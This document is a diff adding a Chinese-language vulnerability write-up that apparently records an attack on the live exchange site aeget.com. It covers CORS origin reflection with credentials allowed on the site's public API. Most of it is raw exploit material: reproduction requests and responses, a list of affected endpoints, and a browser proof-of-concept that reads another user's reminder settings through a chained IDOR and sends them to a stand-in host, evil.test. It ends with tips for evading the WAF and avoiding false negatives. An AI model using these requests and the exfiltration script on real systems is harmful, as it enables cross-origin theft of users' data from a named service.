@@ -1,0 +1,111 @@
+# AEGET 公开 API 全局 CORS 任意 Origin 反射 + Allow-Credentials: true
+
+## 1. 前置条件
+- 目标：https://aeget.com（同网关白标/多部署同样适用，如 linkdevnetwork 域）
+- 无需账号、Cookie 或 Authorization
+- 请求头按前端习惯带 `platform: web` / `version: 1.0.0` / `lang: en` / `tenantId: 4`，实测省略也可
+
+## 2. 复现请求
+
+### 2.1 主证明：任意 Origin 原样反射 + 允许携带凭据
+```
+GET /futures/fapi/market/v1/public/config HTTP/1.1
+Host: aeget.com
+Origin: https://evil.test
+User-Agent: Mozilla/5.0
+platform: web
+```
+```
+HTTP/2 200
+access-control-allow-origin: https://evil.test
+access-control-allow-credentials: true
+{"code":0,"msg":"success","data":{"fundrate":false,...}}
+```
+
+### 2.2 null Origin（沙箱 iframe / file:// / data:）同样放行
+```
+GET /futures/fapi/market/v1/public/symbol/list HTTP/1.1
+Host: aeget.com
+Origin: null
+```
+```
+HTTP/2 200
+access-control-allow-origin: null
+access-control-allow-credentials: true
+（266958 字节交易对配置 JSON）
+```
+
+### 2.3 后缀伪装域也放行（说明没有白名单，纯反射）
+```
+GET /futures/fapi/market/v1/public/config HTTP/1.1
+Host: aeget.com
+Origin: https://aeget.com.evil.test
+```
+```
+HTTP/2 200
+access-control-allow-origin: https://aeget.com.evil.test
+access-control-allow-credentials: true
+```
+
+### 2.4 预检放行（攻击页可带自定义头跨域请求）
+```
+OPTIONS /pro/p/config/coins HTTP/1.1
+Host: aeget.com
+Origin: https://evil.test
+Access-Control-Request-Method: GET
+Access-Control-Request-Headers: authorization,platform
+```
+```
+HTTP/2 200
+access-control-allow-origin: https://evil.test
+access-control-allow-credentials: true
+```
+
+### 2.5 阴性对照（必须有，否则不能定性为应用层 CORS 缺陷）
+```
+GET /futures/fapi/market/v1/public/config HTTP/1.1
+Host: aeget.com
+（不带 Origin）
+```
+```
+HTTP/2 200，无 access-control-allow-origin / access-control-allow-credentials
+```
+同时：`Origin: https://aeget.com`（同源）时也不回 ACAO 头——同源无需，被忽略。
+
+## 3. 受影响的实测路径清单
+- `/futures/fapi/market/v1/public/config`
+- `/futures/fapi/market/v1/public/symbol/list`（266958 B）
+- `/futures/fapi/market/v1/public/event/reminder/settings/user/1`（与未授权 IDOR 叠加 → 跨域读他人提醒配置）
+- `/pro/p/config/coins`
+- `/pro/p/symbol/list`
+- `/uc/p/app/version`
+- OPTIONS 预检：`/pro/p/config/coins`
+
+> 规律：凡挂在 `/futures/fapi/market/v1/public/*`、`/pro/p/*`、`/uc/p/*` 前缀下的公开路由，CORS 头由网关统一按 Origin 反射下发；同微服务的 `internal/**`、`admin/**` 路径段被黑名单拦截（见负向条目 aeget-futures-market-微服务-internal-admin-路径黑名单不可绕过），不在本缺陷范围内。
+
+## 4. 浏览器侧 PoC（任意第三方页面）
+```html
+<!-- 攻击者站点 https://evil.test/poc.html -->
+<script>
+fetch('https://aeget.com/futures/fapi/market/v1/public/event/reminder/settings/user/1',
+      {credentials:'include'})
+  .then(r=>r.json())
+  .then(d=>{ /* d.data 即受害者/任意用户提醒配置，已跨域可读 */ new Image().src='https://evil.test/log?d='+encodeURIComponent(JSON.stringify(d)); });
+</script>
+```
+
+## 5. 判据
+1. 响应 `access-control-allow-origin` 的值 **等于我方 Origin**（不是 `*`）；
+2. 同响应带 `access-control-allow-credentials: true`；
+3. `Origin: null` 与 `https://<victim>.evil.test` 均被回显（无白名单校验）；
+4. OPTIONS 预检 200/204 且回同样两行；
+5. 去掉 Origin 后两行头消失（排除 CDN/反代统一注入）。
+
+5 条全中 = 跨域可读成立。仅 1 条（`*` 无凭据）= 通配 CORS，只能读公开数据，按低危信息暴露处理。
+
+## 6. 常见失败原因
+- 只测了 `Origin: https://<victim 域名>` → 服务端可能对同源直接不回 ACAO，误判为"不反射"。必须用**外部域**发 Origin。
+- 用 `curl -I`（HEAD）：部分网关只在 GET 上挂 CORS 过滤器，HEAD 无头 → 误判阴性。用 `-D- -o /dev/null` + GET。
+- 忘带 UA 被 WAF 打 403，把 403 当成"CORS 不生效"。
+- 测到的是 CDN 层：验证方法就是 5 中的阴性对照——不带 Origin 仍有 ACAO 即非应用缺陷。
+- 命中但目标接口本身要 `Authorization` → 浏览器侧 `credentials:'include'` 也带不来自定义头时，退化为"预检放行 + 免鉴权接口组合"利用，需同时确认存在免鉴权数据接口（本例即 reminder settings IDOR）。
